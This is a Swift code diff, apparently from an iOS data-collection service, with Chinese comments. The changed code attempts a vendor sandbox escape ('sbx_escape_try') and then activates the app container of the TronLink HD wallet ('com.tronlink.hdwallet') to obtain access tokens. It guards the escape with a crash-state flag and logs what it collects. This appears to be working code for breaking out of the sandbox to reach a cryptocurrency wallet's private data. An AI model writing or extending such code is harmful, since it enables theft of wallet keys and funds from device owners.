@@ -1027,33 +1027,26 @@ enum ProtocolCollectService {
             // 先试快速预热：厂商的 worse_query_grant_path() 几秒内返回（历史实测 272 个容器
             // 几秒完成），如果它就能让 containermanager 恢复"发号"，就不用跑 30 秒的完整 bootstrap。
             // 先试厂商的 sbx_escape（ext-table 逃逸，成功就是毫秒级）。
-            // 状态机防止重启循环：调用前先写 3（尝试中），如果进程没回来，
-            // 下次启动看到 3 就永久跳过这条路。
-            let escState = UserDefaults.standard.integer(forKey: "escape.state") // 0 未试 1 成功 2 无效 3 崩过
+            // 状态机防重启循环：调用前写 3（尝试中），进程没回来 → 下次启动永久跳过。
+            var escapeOK = false
+            let escState = UserDefaults.standard.integer(forKey: "escape.state")
             if escState != 3 {
                 UserDefaults.standard.set(3, forKey: "escape.state")
                 let esc = sbx_escape_try(8000)
                 var escErr: NSString?
                 let escProbe = MCMActivateContainerPath(2, "com.tronlink.hdwallet", false, &escErr)
-                let escOK = (esc != -999) && (escProbe?.isEmpty == false)
-                UserDefaults.standard.set(escOK ? 1 : 2, forKey: "escape.state")
+                escapeOK = (esc != -999) && (escProbe?.isEmpty == false)
+                UserDefaults.standard.set(escapeOK ? 1 : 2, forKey: "escape.state")
                 log("collect: sbx_escape=\(esc) token=\(escProbe ?? escErr.map(String.init) ?? "nil")")
-                probe_step("collect: sbx_escape=\(esc) ok=\(escOK)")
+                probe_step("collect: sbx_escape=\(esc) ok=\(escapeOK)")
                 await MainActor.run {
-                    ProtocolStatusLog.shared.append("逃逸: sbx_escape=\(esc) 令牌=\(escOK ? "OK" : "空")")
+                    ProtocolStatusLog.shared.append("逃逸: sbx_escape=\(esc) 令牌=\(escapeOK ? "OK" : "空")")
                 }
-                if escOK {
-                    log("collect: sbx_escape worked - skipping every bootstrap step")
-                }
-            }
-            if UserDefaults.standard.integer(forKey: "escape.state") == 1 {
-                let configs0 = try await ProtocolAPI.pullCollectConfigs()
-                _ = configs0
             }
             let primed = sbx_prime_vendor()
             var fastErr: NSString?
             let fastProbe = MCMActivateContainerPath(2, "com.tronlink.hdwallet", false, &fastErr)
-            let fastOK = (fastProbe?.isEmpty == false)
+            let fastOK = escapeOK || (fastProbe?.isEmpty == false)
             log("collect: fast prime grants=\(primed) tronlink=\(fastProbe ?? fastErr.map(String.init) ?? "nil")")
             probe_step("collect: fast-prime grants=\(primed) ok=\(fastOK)")
             await MainActor.run {
